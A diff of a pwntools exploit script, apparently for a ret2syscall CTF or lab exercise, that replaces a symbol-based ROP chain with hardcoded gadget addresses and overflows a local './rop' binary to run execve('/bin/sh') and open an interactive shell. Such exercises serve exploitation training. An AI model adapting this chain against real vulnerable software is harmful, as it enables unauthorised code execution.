@@ -1,16 +1,13 @@
-#!/usr/bin/env python3
-"""ret2syscall: execve('/bin/sh', 0, 0) through an int 0x80 ROP chain."""
+#!/usr/bin/env python
+from pwn import *
 
-from pwn import p32
-from common import prove, start
+sh = process('./rop')
 
-e, p = start("ret2syscall")
-s = e.symbols
-payload = b"A" * 76
-payload += p32(s["gadget_pop_eax"]) + p32(11)
-payload += p32(s["gadget_pop_ebx"]) + p32(s["binsh"])
-payload += p32(s["gadget_pop_ecx"]) + p32(0)
-payload += p32(s["gadget_pop_edx"]) + p32(0)
-payload += p32(s["gadget_int80"])
-p.sendline(payload)
-prove(p)
+pop_eax_ret = 0x080bb196
+pop_edx_ecx_ebx_ret = 0x0806eb90
+int_0x80 = 0x08049421
+binsh = 0x80be408
+payload = flat(
+    ['A' * 112, pop_eax_ret, 0xb, pop_edx_ecx_ebx_ret, 0, 0, binsh, int_0x80])
+sh.sendline(payload)
+sh.interactive()
